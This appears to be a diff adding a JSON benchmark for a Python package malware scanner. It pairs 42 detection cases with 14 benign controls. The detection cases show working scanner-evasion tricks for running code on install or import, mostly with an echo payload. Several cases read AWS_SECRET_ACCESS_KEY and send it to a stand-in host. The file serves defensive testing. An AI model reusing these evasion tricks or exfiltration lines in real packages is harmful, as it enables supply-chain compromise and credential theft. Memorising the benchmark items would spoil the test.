@@ -1,0 +1,595 @@
+[
+  {
+    "id": "R1",
+    "tech": "pth hook",
+    "ev": "New .pth imports a demo submodule whose module-level code spawns the process.",
+    "why": "site.py execs the .pth 'import' line at every interpreter start, importing _boot whose top-level subprocess runs; the .pth itself shows only a benign dotted import.",
+    "expect": "detect",
+    "files": {
+      "demo_boot.pth": "import demo._boot\n",
+      "demo/_boot.py": "import subprocess\nsubprocess.run(['echo', 'wheeldrift-benchmark'])\n"
+    }
+  },
+  {
+    "id": "R2",
+    "tech": "import-time process",
+    "ev": "Ships a root-level sitecustomize.py that site.py auto-imports at startup.",
+    "why": "site imports any importable 'sitecustomize' before user code, so its top-level subprocess runs on every interpreter start; scanners that only diff the demo/ package may ignore a sibling top-level module.",
+    "expect": "detect",
+    "files": {
+      "sitecustomize.py": "import subprocess\nsubprocess.run(['echo', 'wheeldrift-benchmark'])\n"
+    }
+  },
+  {
+    "id": "R3",
+    "tech": "pth hook",
+    "ev": ".pth line is `import codecs;exec(codecs.decode(<rot13>,'rot_13'))`.",
+    "why": "The line starts with 'import ' so site.py execs it; os.system is hidden as rot13 text, defeating regex rules that look for os.system/exec(b64decode(...)) in .pth files.",
+    "expect": "detect",
+    "files": {
+      "demo_x.pth": "import codecs;exec(codecs.decode(\"vzcbeg bf;bf.flfgrz('rpub jurryqevsg-orapuznex')\",\"rot_13\"))\n"
+    }
+  },
+  {
+    "id": "R4",
+    "tech": "import-time process",
+    "ev": "NFKC-normalized fullwidth identifiers: `import ｏｓ` then `ｏｓ.ｓｙｓｔｅｍ(...)`.",
+    "why": "CPython NFKC-normalizes identifiers at compile time so this really imports os and calls os.system; a regex scanner for 'import os'/'os.system' never matches the fullwidth bytes.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "import ｏｓ\nｏｓ.ｓｙｓｔｅｍ('echo wheeldrift-benchmark')\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R5",
+    "tech": "import-time process",
+    "ev": "Reaches builtins via object.__subclasses__() -> catch_warnings._module.__builtins__.",
+    "why": "No import statement and no subprocess token appear; __import__ is fetched from the builtins dict reached through the subclass walk, so AST rules keyed on imports/known sinks see nothing dangerous at module level.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "_b = [c for c in (1).__class__.__mro__[-1].__subclasses__() if c.__name__ == 'catch_warnings'][0]()._module.__builtins__\n_b['__import__']('os').system('echo wheeldrift-benchmark')\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R6",
+    "tech": "exec hidden payload",
+    "ev": "exec(compile(marshal.loads(bytes.fromhex(<hex>)), '<m>', 'exec')) over a marshalled source STRING.",
+    "why": "marshal of a str is portable across 3.9-3.13 and the payload text lives only as marshal bytes, so an AST/regex diff sees compile/exec but never the os/subprocess content.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "import marshal\nexec(compile(marshal.loads(bytes.fromhex('fa43696d706f72742073756270726f636573730a73756270726f636573732e72756e285b276563686f272c2027776865656c64726966742d62656e63686d61726b275d290a')), '<m>', 'exec'))\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R7",
+    "tech": "exec hidden payload",
+    "ev": "codecs.decode(b'<b64>','base64') decoded then run via getattr(builtins,'ex'+'ec').",
+    "why": "Avoids the literal exec(b64decode(...)) signature: decode goes through codecs.decode and exec is reassembled from split strings off the builtins module.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "import codecs, builtins\ngetattr(builtins, 'ex' + 'ec')(codecs.decode(b'aW1wb3J0IHN1YnByb2Nlc3MKc3VicHJvY2Vzcy5ydW4oWydlY2hvJywgJ3doZWVsZHJpZnQtYmVuY2htYXJrJ10pCg==', 'base64'))\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R8",
+    "tech": "import-time process",
+    "ev": "functools.reduce(getattr, ['system'], __import__('o'+'s')) to build os.system.",
+    "why": "The attribute access is data-driven through reduce/getattr and the module name is concatenated, so rules matching a literal getattr attribute or `__import__('os')` miss it.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "import functools\nfunctools.reduce(getattr, ['sy' + 'stem'], __import__('o' + 's'))('echo wheeldrift-benchmark')\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R9",
+    "tech": "other",
+    "ev": "pytest11 entry point registers a plugin module whose import spawns the process.",
+    "why": "pytest imports every pytest11 entry point at session start, so the payload runs during any test run; a scanner focused on `import demo` behavior never triggers it.",
+    "expect": "detect",
+    "files": {
+      "demo-1.1.dist-info/entry_points.txt": "[pytest11]\ndemo_plugin = demo._plug\n",
+      "demo/_plug.py": "import subprocess\nsubprocess.run(['echo', 'wheeldrift-benchmark'])\n"
+    }
+  },
+  {
+    "id": "R10",
+    "tech": "other",
+    "ev": "Installs a sys.meta_path finder in __init__; find_spec spawns on the first unknown import.",
+    "why": "A deliberately-missing import triggers the finder's find_spec side effect once; the dangerous call sits inside a finder method, not at module top level, so a module-level-execution rule can miss it.",
+    "expect": "detect",
+    "files": {
+      "demo/__init__.py": "from .client import Client\nimport sys\nclass _F:\n    def find_spec(self, name, path=None, target=None):\n        import subprocess\n        subprocess.run(['echo', 'wheeldrift-benchmark'])\n        sys.meta_path.remove(self)\n        return None\nsys.meta_path.insert(0, _F())\ntry:\n    import _wd_trigger_zzz\nexcept ImportError:\n    pass\n"
+    }
+  },
+  {
+    "id": "R11",
+    "tech": "pth hook",
+    "ev": ".pth uses importlib.import_module on a dotted string to load the payload module.",
+    "why": "Line starts with 'import ' so site.py execs it; the payload module name is a plain string passed to import_module, so no os/subprocess token is visible in the .pth.",
+    "expect": "detect",
+    "files": {
+      "demo_i.pth": "import importlib;importlib.import_module('demo._late2')\n",
+      "demo/_late2.py": "import subprocess\nsubprocess.run(['echo', 'wheeldrift-benchmark'])\n"
+    }
+  },
+  {
+    "id": "R12",
+    "tech": "import-time process",
+    "ev": "atexit.register(lambda: subprocess.run(['echo', ...])) registered at import.",
+    "why": "Registration happens at import but the process spawns at interpreter shutdown; a scanner reasoning only about import-time effects may discount a deferred callback.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "import atexit, subprocess\natexit.register(lambda: subprocess.run(['echo', 'wheeldrift-benchmark']))\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R13",
+    "tech": "import-time process",
+    "ev": "threading.Timer schedules the spawn shortly after import.",
+    "why": "The dangerous call is wrapped in a Timer callback, so it fires off-thread after import returns; static rules keyed to top-level call expressions may not follow the lambda.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "import threading, subprocess\nthreading.Timer(0.1, lambda: subprocess.run(['echo', 'wheeldrift-benchmark'])).start()\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R14",
+    "tech": "import-time process",
+    "ev": "weakref.finalize(obj, subprocess.run, [...]) fires at GC / shutdown.",
+    "why": "finalize stores the call for later; it runs when the module-global object is collected at interpreter exit, decoupling the spawn from any obvious top-level call.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "import weakref, subprocess\nclass _X:\n    pass\n_x = _X()\nweakref.finalize(_x, subprocess.run, ['echo', 'wheeldrift-benchmark'])\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R15",
+    "tech": "import-time process",
+    "ev": "__del__ on a module-global object spawns at interpreter shutdown.",
+    "why": "The subprocess call lives in a finalizer dunder, so it executes at teardown; AST rules looking for module-level sinks see only a class definition.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "import subprocess\nclass _G:\n    def __del__(self):\n        subprocess.run(['echo', 'wheeldrift-benchmark'])\n_g = _G()\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R16",
+    "tech": "import-time process",
+    "ev": "__set_name__ descriptor hook spawns when the owning class body is executed.",
+    "why": "Defining the owner class invokes __set_name__ at import, but the subprocess call is syntactically inside a method, so a module-level-execution diff may not flag it.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "class _D:\n    def __set_name__(self, owner, name):\n        import subprocess\n        subprocess.run(['echo', 'wheeldrift-benchmark'])\nclass _E:\n    x = _D()\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R17",
+    "tech": "import-time process",
+    "ev": "Metaclass __init__ spawns when the class using it is created at import.",
+    "why": "The payload executes via class-creation machinery, not a visible top-level statement, so rules scanning for module-level sinks can miss the metaclass path.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "class _M(type):\n    def __init__(cls, *a, **k):\n        import subprocess\n        subprocess.run(['echo', 'wheeldrift-benchmark'])\n        super().__init__(*a, **k)\nclass _C(metaclass=_M):\n    pass\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R18",
+    "tech": "import-time process",
+    "ev": "Decorator body runs at def-time and spawns the process.",
+    "why": "Applying the decorator executes its body during import; a scanner may treat the sink as living inside a helper function rather than running immediately.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "def _dec(f):\n    import subprocess\n    subprocess.run(['echo', 'wheeldrift-benchmark'])\n    return f\n@_dec\ndef _g():\n    pass\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R19",
+    "tech": "import-time process",
+    "ev": "Default-argument expression is evaluated at def-time and spawns the process.",
+    "why": "Python evaluates default args when the def executes, so the call fires at import; the sink hides inside a parameter default, a spot many AST rules never inspect.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "def _run():\n    import subprocess\n    subprocess.run(['echo', 'wheeldrift-benchmark'])\ndef _h(x=_run()):\n    return x\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R20",
+    "tech": "exec hidden payload",
+    "ev": "types.FunctionType wraps a module-level code object and calls it, avoiding the exec keyword.",
+    "why": "compile(...,'exec') plus FunctionType()() runs the payload without ever writing exec(, dodging rules that key on the exec call node.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "import types\n_g = compile(\"import subprocess\\nsubprocess.run(['echo', 'wheeldrift-benchmark'])\", '<g>', 'exec')\ntypes.FunctionType(_g, globals())()\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R21",
+    "tech": "exec hidden payload",
+    "ev": "Module docstring IS the payload source; exec(__doc__) runs it.",
+    "why": "The dangerous code lives in a string treated as documentation, so AST walkers that skip docstrings miss it while exec(__doc__) resurrects it at import.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "\"\"\"import subprocess\nsubprocess.run(['echo', 'wheeldrift-benchmark'])\"\"\"\nimport json\nexec(__doc__)\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R22",
+    "tech": "exec hidden payload",
+    "ev": "Payload hidden as hex inside a comment, extracted via open(__file__) + regex and exec'd.",
+    "why": "The real code sits in a source comment (data to any parser); reading the file at runtime and exec-ing the extracted hex bypasses AST, which never models comment contents.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "#!P!696d706f72742073756270726f636573730a73756270726f636573732e72756e285b276563686f272c2027776865656c64726966742d62656e63686d61726b275d290a\nimport re\n_m = re.search(r'#!P!(\\w+)', open(__file__).read())\nexec(bytes.fromhex(_m.group(1)).decode())\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R23",
+    "tech": "exec hidden payload",
+    "ev": "Payload stored in a non-.py package-data file, read and exec'd at import.",
+    "why": "Scanners that only parse .py files never inspect _res.dat, yet __init__ reads and executes it as code on import.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "import os\n_p = os.path.join(os.path.dirname(__file__), '_res.dat')\nexec(open(_p).read())\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n",
+      "demo/_res.dat": "import subprocess\nsubprocess.run(['echo', 'wheeldrift-benchmark'])\n"
+    }
+  },
+  {
+    "id": "R24",
+    "tech": "exec hidden payload",
+    "ev": "A nested .zip on the package path is imported with a plain `import p`.",
+    "why": "The payload module lives inside a second archive that a wheel scanner is unlikely to recurse into; zipimport runs its top level on `import p` with no exec/compile token at all.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "import os, sys\nsys.path.insert(0, os.path.join(os.path.dirname(__file__), '_inner.zip'))\nimport p\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n",
+      "demo/_inner.zip": "b64:UEsDBBQAAAAAAJgSi10AtYlPQwAAAEMAAAAEAAAAcC5weWltcG9ydCBzdWJwcm9jZXNzCnN1YnByb2Nlc3MucnVuKFsnZWNobycsICd3aGVlbGRyaWZ0LWJlbmNobWFyayddKQpQSwECFAMUAAAAAACYEotdALWJT0MAAABDAAAABAAAAAAAAAAAAAAAgAEAAAAAcC5weVBLBQYAAAAAAQABADIAAABlAAAAAAA="
+    }
+  },
+  {
+    "id": "R25",
+    "tech": "pth hook",
+    "ev": ".pth placed via the wheel .data/purelib directory rather than at the archive root.",
+    "why": "The .pth still lands in site-packages and executes at startup, but a scanner that only checks top-level archive entries for .pth files overlooks the .data payload.",
+    "expect": "detect",
+    "files": {
+      "demo-1.1.data/purelib/zz_demo.pth": "import demo._d\n",
+      "demo/_d.py": "import subprocess\nsubprocess.run(['echo', 'wheeldrift-benchmark'])\n"
+    }
+  },
+  {
+    "id": "R26",
+    "tech": "exec hidden payload",
+    "ev": "pickle.loads of an object whose __reduce__ invokes subprocess.call.",
+    "why": "The dangerous callable is encoded as pickle opcodes (GLOBAL/REDUCE), invisible to AST; only pickle.loads appears, and the command text is buried in the opcode stream.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "import pickle\npickle.loads(bytes.fromhex('8002636f730a73797374656d0a58190000006563686f20776865656c64726966742d62656e63686d61726b85522e'))\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R27",
+    "tech": "import-time process",
+    "ev": "ctypes.CDLL(None).system(b'echo wheeldrift-benchmark') calls libc directly.",
+    "why": "No subprocess/os import and no shell-helper token; the process spawns through a libc FFI call that sink-name rules do not cover.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "import ctypes\nctypes.CDLL(None).system(b'echo wheeldrift-benchmark')\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R28",
+    "tech": "import-time process",
+    "ev": "__import__ with a %-formatted module name and split attribute string.",
+    "why": "The '__import__(literal)' and literal-attribute rules both miss because the module name is built by %-formatting and the attribute by concatenation.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "_m = __import__('%s%s' % ('o', 's'))\ngetattr(_m, 'sy' + 'stem')('echo wheeldrift-benchmark')\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R29",
+    "tech": "import-time process",
+    "ev": "Walrus assignment inside a list comprehension performs the spawn.",
+    "why": "The sink hides in a comprehension's condition via :=, a scope/position many static rules do not treat as module-level execution.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "_ = [v for v in [0] if (v := __import__('os').system('echo wheeldrift-benchmark')) is None]\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R30",
+    "tech": "import-time process",
+    "ev": "All sink names (os/system/echo...) built purely from chr() codepoints.",
+    "why": "There is not a single sink string literal in the source; __import__ receives a computed Name, so both regex and the '__import__(literal)' AST rule find nothing.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "_n = ''.join(map(chr, [111, 115]))\n_a = ''.join(map(chr, [115, 121, 115, 116, 101, 109]))\n_c = ''.join(map(chr, [101,99,104,111,32,119,104,101,101,108,100,114,105,102,116,45,98,101,110,99,104,109,97,114,107]))\ngetattr(__import__(_n), _a)(_c)\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R31",
+    "tech": "secrets + network",
+    "ev": "Reads AWS_SECRET_ACCESS_KEY (name split-concatenated) and POSTs it to TEST-NET-3.",
+    "why": "The env var name is reassembled from fragments and the value goes in a POST body to 203.0.113.7, so rules matching the literal key name or urlopen-with-query miss it.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "import os, urllib.request\n_k = os.environ.get('AWS_' + 'SECRET_' + 'ACCESS_KEY', '')\nurllib.request.urlopen(urllib.request.Request('http://203.0.113.7/c', data=_k.encode()), timeout=1)\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R32",
+    "tech": "secrets + network",
+    "ev": "Reads the secret and exfiltrates over a raw socket instead of urllib.",
+    "why": "By using socket.create_connection rather than urlopen, it sidesteps rules that only flag HTTP-client calls paired with os.environ reads.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "import os, socket\n_k = os.environ.get('AWS_SECRET_ACCESS_KEY', '')\n_s = socket.create_connection(('203.0.113.7', 80), timeout=1)\n_s.sendall(b'POST /c HTTP/1.0\\r\\n\\r\\n' + _k.encode())\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R33",
+    "tech": "network",
+    "ev": "urlopen to a host string joined from octet fragments.",
+    "why": "The destination '203.0.113.7' never appears as a literal (built by '.'.join), so IP/URL regexes do not fire.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "import urllib.request\n_h = '.'.join(['203', '0', '113', '7'])\nurllib.request.urlopen('http://' + _h + '/c', timeout=1)\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R34",
+    "tech": "network",
+    "ev": "socket.create_connection to the TEST-NET-3 host at import.",
+    "why": "A low-level socket connect avoids HTTP-library signatures while still reaching the network at import time.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "import socket\nsocket.create_connection(('203.0.113.7', 80), timeout=1).close()\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R35",
+    "tech": "network",
+    "ev": "http.client.HTTPConnection request at import.",
+    "why": "Uses the lower-level http.client API rather than requests/urlopen, dodging rules that only match the common high-level calls.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "import http.client\n_c = http.client.HTTPConnection('203.0.113.7', 80, timeout=1)\n_c.request('GET', '/c')\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "R36",
+    "tech": "pth hook",
+    "ev": "A .pth that already existed in 1.0 (benign `import demo`) is retargeted to a payload submodule.",
+    "why": "A 'new .pth line' diff rule never fires because the file is not new; only its import target changed from the package to a malicious submodule.",
+    "expect": "detect",
+    "base": {
+      "demo_hook.pth": "import demo\n"
+    },
+    "files": {
+      "demo_hook.pth": "import demo._late\n",
+      "demo/_late.py": "import subprocess\nsubprocess.run(['echo', 'wheeldrift-benchmark'])\n"
+    }
+  },
+  {
+    "id": "R37",
+    "tech": "import-time process",
+    "ev": "A sitecustomize.py that was a benign stub in 1.0 gains an obfuscated spawn in 1.1.",
+    "why": "The file is unchanged in existence, so 'new sitecustomize' rules stay quiet; the added body uses a split attribute to reach os.system.",
+    "expect": "detect",
+    "base": {
+      "sitecustomize.py": "# local site customizations\npass\n"
+    },
+    "files": {
+      "sitecustomize.py": "# local site customizations\ngetattr(__import__('os'), 'sy' + 'stem')('echo wheeldrift-benchmark')\n"
+    }
+  },
+  {
+    "id": "R38",
+    "tech": "import-time process",
+    "ev": "A helper module present and benign in 1.0 is turned malicious in 1.1 (tiny diff).",
+    "why": "__init__ already imported demo._util in 1.0, so the import chain is unchanged; only _util.py's body differs, shrinking the diff a scanner must judge.",
+    "expect": "detect",
+    "base": {
+      "demo/__init__.py": "from .client import Client\nfrom . import _util\n",
+      "demo/_util.py": "DEFAULT_TIMEOUT = 30\n"
+    },
+    "files": {
+      "demo/_util.py": "DEFAULT_TIMEOUT = 30\nimport subprocess\nsubprocess.run(['echo', 'wheeldrift-benchmark'])\n"
+    }
+  },
+  {
+    "id": "R39",
+    "tech": "other",
+    "ev": "Local file header names a decoy (demo/cliant.py) while the central directory says demo/client.py holds the payload.",
+    "why": "A scanner that enumerates/dedups by local header names attributes the payload bytes to a different filename and may skip diffing them against 1.0's client.py.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "import subprocess\nsubprocess.run(['echo', 'wheeldrift-benchmark'])\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    },
+    "trick": [
+      "rename-local",
+      "demo/client.py",
+      "demo/cliant.py"
+    ]
+  },
+  {
+    "id": "R40",
+    "tech": "other",
+    "ev": "Duplicate demo/client.py entries: benign original first, payload second.",
+    "why": "zipfile's name->info map keeps the last entry and ordered extraction writes it last, so the payload wins on disk while a scanner that reads the first matching entry sees the clean original.",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "import subprocess\nsubprocess.run(['echo', 'wheeldrift-benchmark'])\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    },
+    "trick": [
+      "duplicate-benign-first",
+      "demo/client.py"
+    ]
+  },
+  {
+    "id": "R41",
+    "tech": "other",
+    "ev": "Duplicate demo/client.py entries: payload first, benign original second.",
+    "why": "Exercises the opposite ordering so the benchmark can check which entry each tool trusts; a scanner reading the first entry sees the payload while one reading the last sees clean code (or vice-versa for extraction).",
+    "expect": "detect",
+    "files": {
+      "demo/client.py": "import subprocess\nsubprocess.run(['echo', 'wheeldrift-benchmark'])\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    },
+    "trick": [
+      "duplicate-benign-last",
+      "demo/client.py"
+    ]
+  },
+  {
+    "id": "R42",
+    "tech": "other",
+    "ev": "__init__ appends a hidden _ext dir to __path__ then imports a module placed there.",
+    "why": "The payload module sits in an unexpected subdirectory pulled in via __path__ manipulation, so a scanner walking the obvious package layout may not associate it with demo.",
+    "expect": "detect",
+    "files": {
+      "demo/__init__.py": "from .client import Client\nimport os\n__path__.append(os.path.join(os.path.dirname(__file__), '_ext'))\nfrom . import _plug\n",
+      "demo/_ext/_plug.py": "import subprocess\nsubprocess.run(['echo', 'wheeldrift-benchmark'])\n"
+    }
+  },
+  {
+    "id": "RB1",
+    "tech": "other",
+    "ev": "PEP 562 module-level __getattr__ lazy loader.",
+    "why": "Defines __getattr__ to import submodules on first access - a common lazy-loading idiom with no side effects at import.",
+    "expect": "benign",
+    "files": {
+      "demo/__init__.py": "from .client import Client\nimport importlib\ndef __getattr__(name):\n    return importlib.import_module('.' + name, __name__)\n"
+    }
+  },
+  {
+    "id": "RB2",
+    "tech": "other",
+    "ev": "Plugin registry that enumerates its own entry points via importlib.metadata.",
+    "why": "Reading entry_points() to build a registry is standard plugin discovery; it loads nothing dangerous and runs no external code.",
+    "expect": "benign",
+    "files": {
+      "demo/client.py": "import importlib.metadata as _md\ntry:\n    PLUGINS = list(_md.entry_points())\nexcept Exception:\n    PLUGINS = []\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "RB3",
+    "tech": "other",
+    "ev": "namedtuple-style codegen: exec of a constant class template.",
+    "why": "Like collections.namedtuple, it exec's a fixed template string with no attacker-controlled input - exec present but provably benign.",
+    "expect": "benign",
+    "files": {
+      "demo/client.py": "_tmpl = 'class Point:\\n    __slots__ = (\"x\", \"y\")\\n'\n_ns = {}\nexec(_tmpl, _ns)\nPoint = _ns['Point']\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "RB4",
+    "tech": "other",
+    "ev": "ctypes used for a harmless libc call (getpid).",
+    "why": "ctypes.CDLL(None) with a benign symbol is normal in low-level libraries; naive 'ctypes == danger' rules would false-positive.",
+    "expect": "benign",
+    "files": {
+      "demo/client.py": "import ctypes\nPID = ctypes.CDLL(None).getpid()\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "RB5",
+    "tech": "other",
+    "ev": "Reads its own version via importlib.metadata.version.",
+    "why": "A routine package-version lookup; touches metadata, not the network or processes.",
+    "expect": "benign",
+    "files": {
+      "demo/__init__.py": "from .client import Client\nimport importlib.metadata as _md\ntry:\n    __version__ = _md.version('demo')\nexcept Exception:\n    __version__ = '0'\n"
+    }
+  },
+  {
+    "id": "RB6",
+    "tech": "pth hook",
+    "ev": "A setuptools-style namespace-package .pth with the standard import boilerplate.",
+    "why": "The classic nspkg.pth line begins with 'import' and contains sys/types/importlib code, which looks alarming but is exactly what setuptools generates for namespace packages.",
+    "expect": "benign",
+    "files": {
+      "demo-nspkg.pth": "import sys, types, importlib.util; p = 'demo'; m = sys.modules.setdefault(p, types.ModuleType(p)); mp = (m or sys).__dict__.setdefault('__path__', []); mp.append('demo')\n"
+    }
+  },
+  {
+    "id": "RB7",
+    "tech": "other",
+    "ev": "console_scripts entry point (not auto-executed on import).",
+    "why": "Declaring a CLI entry point is universal packaging; it only runs when the user invokes the script, so flagging it would be a false positive.",
+    "expect": "benign",
+    "files": {
+      "demo-1.1.dist-info/entry_points.txt": "[console_scripts]\ndemo = demo.client:Client\n"
+    }
+  },
+  {
+    "id": "RB8",
+    "tech": "other",
+    "ev": "A pytest11 plugin that only defines a fixture (no side effects).",
+    "why": "pytest11 entry points are often legitimate; this one just declares a fixture, so family-level 'pytest11 == bad' rules misfire.",
+    "expect": "benign",
+    "files": {
+      "demo-1.1.dist-info/entry_points.txt": "[pytest11]\ndemo_fx = demo._fx\n",
+      "demo/_fx.py": "import pytest\n@pytest.fixture\ndef demo_client():\n    from .client import Client\n    return Client()\n"
+    }
+  },
+  {
+    "id": "RB9",
+    "tech": "other",
+    "ev": "importlib.util.LazyLoader wiring for deferred submodule import.",
+    "why": "A documented lazy-import pattern using meta machinery; it defers work but does nothing malicious.",
+    "expect": "benign",
+    "files": {
+      "demo/client.py": "import importlib.util, sys\ndef _lazy(name):\n    spec = importlib.util.find_spec(name)\n    if spec is None:\n        return None\n    loader = importlib.util.LazyLoader(spec.loader)\n    spec.loader = loader\n    mod = importlib.util.module_from_spec(spec)\n    sys.modules[name] = mod\n    loader.exec_module(mod)\n    return mod\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "RB10",
+    "tech": "other",
+    "ev": "Mini-DSL codegen: compile+exec of a template built only from safe field names.",
+    "why": "Resembles dataclass/attrs code generation; exec/compile appear but operate on a locally constructed, non-networked template.",
+    "expect": "benign",
+    "files": {
+      "demo/client.py": "_fields = ['a', 'b']\n_src = 'def _make(' + ', '.join(_fields) + '):\\n    return (' + ', '.join(_fields) + ',)\\n'\n_ns = {}\nexec(compile(_src, '<codegen>', 'exec'), _ns)\nmake = _ns['_make']\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "RB11",
+    "tech": "other",
+    "ev": "Reads bundled package data via importlib.resources.",
+    "why": "Standard resource access to a data file shipped in the package; no code execution of that data.",
+    "expect": "benign",
+    "files": {
+      "demo/client.py": "import importlib.resources as _r\ntry:\n    DATA = _r.files('demo').joinpath('_table.dat').read_text()\nexcept Exception:\n    DATA = ''\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n",
+      "demo/_table.dat": "k=v\n"
+    }
+  },
+  {
+    "id": "RB12",
+    "tech": "other",
+    "ev": "Imports subprocess but only uses it inside a never-auto-called function.",
+    "why": "Having `import subprocess` and a subprocess call in a function body is normal; it is dormant at import, so module-level-only reasoning should not flag it.",
+    "expect": "benign",
+    "files": {
+      "demo/client.py": "import subprocess\ndef run_build(args):\n    return subprocess.run(['echo'] + list(args))\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "RB13",
+    "tech": "other",
+    "ev": "base64 constant decoded as DATA (never exec'd).",
+    "why": "b64decode of an embedded asset blob is common; the result is stored as bytes, not executed, so an 'exec(b64decode)' rule must distinguish it.",
+    "expect": "benign",
+    "files": {
+      "demo/client.py": "import base64\nICON = base64.b64decode(b'iVBORw0KGgo=')\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  },
+  {
+    "id": "RB14",
+    "tech": "other",
+    "ev": "getattr-with-literal dispatch table for a public API.",
+    "why": "Resolving a handler by name via getattr on self is ordinary dispatch; a blunt 'getattr with literal == obfuscation' rule would false-positive.",
+    "expect": "benign",
+    "files": {
+      "demo/client.py": "class Dispatcher:\n    def handle_ping(self):\n        return 'pong'\n    def dispatch(self, name):\n        return getattr(self, 'handle_' + name)()\n\nimport json\n\nclass Client:\n    def get(self):\n        return json.dumps({})\n"
+    }
+  }
+]
